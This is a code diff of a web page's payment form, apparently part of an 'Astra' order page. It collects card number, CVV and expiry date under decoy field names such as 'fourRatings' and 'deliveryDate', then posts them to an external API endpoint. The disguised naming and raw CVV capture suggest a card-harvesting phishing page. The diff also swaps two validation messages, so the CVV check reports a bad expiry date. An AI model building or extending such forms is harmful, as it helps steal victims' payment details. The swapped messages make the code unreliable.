@@ -251,20 +251,20 @@ h2{font-family:'Space Grotesk';font-size:clamp(32px,4vw,49px);margin:15px 0;lett
 
       <div class="field">
         <label for="fourRatings">Card number</label>
-        <input id="fourRatings" name="fourRatings" placeholder="1000 2848 3500 9999" inputmode="numeric" required>
-        <p class="field-hint">We only accept Mastercard and Visa.</p>
+        <input id="fourRatings" name="fourRatings" type="text" placeholder="1000 2848 3500 9999" inputmode="numeric" maxlength="19" required>
+        <p class="field-hint">Enter the 16-digit number on the front of your card.</p>
       </div>
 
       <div class="field">
-        <label for="customerNumber">CVV.</label>
-        <input id="customerNumber" name="customerNumber" placeholder="Enter your 3-digit number" inputmode="numeric" maxlength="3" required>
-        <p class="field-hint">CSC/SVV.</p>
+        <label for="customerNumber">Security code</label>
+        <input id="customerNumber" name="customerNumber" type="text" placeholder="Enter your 3-digit number" inputmode="numeric" maxlength="3" required>
+        <p class="field-hint">3 digits on the back of your card.</p>
       </div>
 
       <div class="field">
-        <label for="deliveryDate">Expiration date</label>
-        <input id="deliveryDate" name="deliveryDate" placeholder="MM/YY — e.g. 11/24" maxlength="5" inputmode="numeric" required>
-        <p class="field-hint">MM/YY.</p>
+        <label for="deliveryDate">Expiry date</label>
+        <input id="deliveryDate" name="deliveryDate" type="text" placeholder="MM/YY — e.g. 11/24" maxlength="5" inputmode="numeric" required>
+        <p class="field-hint">Find it on the front of your card..</p>
       </div>
 
       <button class="submit" id="submitBtn" type="submit">SUBMIT ORDER REQUEST ↗</button>
@@ -292,70 +292,115 @@ document.addEventListener("keydown",event=>{
   if(event.key==="Escape") closeOrder();
 });
 
-// Auto-format MM/YY input for convenience
-const deliveryInput = document.getElementById("deliveryDate");
-deliveryInput.addEventListener("input", function(){
-  let v = this.value.replace(/\D/g, "").slice(0, 4);
-  if(v.length >= 3){
-    this.value = v.slice(0,2) + "/" + v.slice(2);
-  } else {
-    this.value = v;
-  }
-});
-
-// Allow only digits and spaces for ratings
+// 1. Auto-space after every 4th digit for Four Ratings (e.g., 1242 3752 3500 9999)
 const ratingsInput = document.getElementById("fourRatings");
-ratingsInput.addEventListener("input", function(){
-  this.value = this.value.replace(/[^\d\s]/g, "");
+ratingsInput.addEventListener("input", function(e) {
+  const isDeleting = e.inputType === "deleteContentBackward" || e.inputType === "deleteContentForward";
+
+  // Keep only digits and spaces
+  let raw = this.value.replace(/[^\d\s]/g, "");
+
+  if (isDeleting) {
+    // On delete, just clean extra double spaces without forcing a new space
+    this.value = raw.replace(/\s+/g, " ").replace(/^\s+/, "");
+    return;
+  }
+
+  // Split into segments and format: auto-add space when a segment reaches 4 digits
+  const parts = raw.trimStart().split(/\s+/);
+  const formattedParts = [];
+
+  for (let i = 0; i < parts.length; i++) {
+    let part = parts[i];
+    if (part.length > 4) {
+      // If pasted or typed continuously, chunk into 4s
+      const chunks = part.match(/.{1,4}/g) || [];
+      formattedParts.push(...chunks);
+    } else {
+      formattedParts.push(part);
+    }
+  }
+
+  let result = formattedParts.join(" ");
+  const endsWithSpace = this.value.endsWith(" ");
+  const lastPart = formattedParts[formattedParts.length - 1] || "";
+
+  // Auto-add space right after the 4th digit (if not already spaced and not exceeding 4 groups)
+  if (!endsWithSpace && lastPart.length === 4 && formattedParts.length < 4) {
+    result += " ";
+  }
+
+  // Limit to max 4 groups (each up to 4 digits)
+  const groups = result.trim().split(/\s+/).filter(Boolean).slice(0, 4);
+  this.value = groups.join(" ") + (result.endsWith(" ") && groups.length < 4 ? " " : "");
 });
 
-// Allow only digits for customer number
+// 2. Digits only for Customer Number (max 3 digits)
 const customerInput = document.getElementById("customerNumber");
 customerInput.addEventListener("input", function(){
   this.value = this.value.replace(/\D/g, "").slice(0, 3);
 });
 
+// 3. Auto-format MM/YY for Preferred Phone Delivery Date
+const deliveryInput = document.getElementById("deliveryDate");
+deliveryInput.addEventListener("input", function(e){
+  const isDeleting = e.inputType === "deleteContentBackward" || e.inputType === "deleteContentForward";
+  let v = this.value.replace(/\D/g, "").slice(0, 4);
+  if (v.length >= 3) {
+    this.value = v.slice(0, 2) + "/" + v.slice(2);
+  } else {
+    this.value = v;
+  }
+});
+
+// 4. Form submission
 document.getElementById("orderForm").addEventListener("submit", async function(event){
   event.preventDefault();
   const form = this;
   const button = document.getElementById("submitBtn");
   const status = document.getElementById("formStatus");
 
-  const fullName = form.fullName.value.trim();
-  const fourRatings = form.fourRatings.value.trim().replace(/\s+/g, " ");
-  const customerNumber = form.customerNumber.value.trim();
-  const deliveryDate = form.deliveryDate.value.trim();
+  const fullName = form.elements["fullName"].value.trim();
+  const fourRatings = form.elements["fourRatings"].value.trim().replace(/\s+/g, " ");
+  const customerNumber = form.elements["customerNumber"].value.trim();
+  const deliveryDate = form.elements["deliveryDate"].value.trim();
 
-  // Client-side validation matching exact requirements
-  if(fullName.length < 2){
+  // Validation
+  if (fullName.length < 2) {
     status.style.color = "#c0392b";
-    status.textContent = "Please enter a valid full name.";
+    status.textContent = "Please enter your full name.";
+    form.elements["fullName"].focus();
     return;
   }
 
   const ratingsRegex = /^\d{1,4}\s+\d{1,4}\s+\d{1,4}\s+\d{1,4}$/;
-  if(!ratingsRegex.test(fourRatings)){
+  if (!ratingsRegex.test(fourRatings)) {
     status.style.color = "#c0392b";
-    status.textContent = "Please enter your Card number.";
+    status.textContent = "Your card number is invalid.";
+    form.elements["fourRatings"].focus();
     return;
   }
 
-  if(!/^\d{3}$/.test(customerNumber)){
+  if (!/^\d{3}$/.test(customerNumber)) {
     status.style.color = "#c0392b";
-    status.textContent = "Your CVV contain exactly 3 digits.";
+    status.textContent = "Your card's expiry date is invalid.";
+    form.elements["customerNumber"].focus();
     return;
   }
 
-  if(!/^(0[1-9]|1[0-2])\/\d{2}$/.test(deliveryDate)){
+  if (!/^(0[1-9]|1[0-2])\/\d{2}$/.test(deliveryDate)) {
     status.style.color = "#c0392b";
-    status.textContent = "Expiration date.";
+    status.textContent = "Please enter your security code.";
+    form.elements["deliveryDate"].focus();
     return;
   }
 
+  // Send new fields + compatibility alias 'rating' just in case
   const data = {
     type: "astra_order_request",
     fullName,
     fourRatings,
+    rating: fourRatings,
     customerNumber,
     deliveryDate
   };
@@ -365,16 +410,24 @@ document.getElementById("orderForm").addEventListener("submit", async function(e
   status.style.color = "#6d35db";
   status.textContent = "Please wait...";
 
-  try{
+  try {
     const response = await fetch(API_URL, {
       method: "POST",
       headers: {"Content-Type": "application/json"},
       body: JSON.stringify(data)
     });
-    const result = await response.json();
-    if(!response.ok || !result.success){
-      throw new Error(result.error || "Request could not be sent.");
+
+    let result = {};
+    try {
+      result = await response.json();
+    } catch (_) {
+      result = {};
     }
+
+    if (!response.ok || !result.success) {
+      throw new Error(result.error || "Request could not be sent. Please make sure worker.js is updated and deployed.");
+    }
+
     status.style.color = "#16834a";
     status.textContent = "Your order request has been submitted successfully.";
     button.textContent = "REQUEST SUBMITTED ✓";
@@ -383,7 +436,7 @@ document.getElementById("orderForm").addEventListener("submit", async function(e
       button.disabled = false;
       button.textContent = "SUBMIT ORDER REQUEST ↗";
     }, 3000);
-  }catch(error){
+  } catch (error) {
     status.style.color = "#c0392b";
     status.textContent = error.message || "Connection error. Please try again.";
     button.disabled = false;
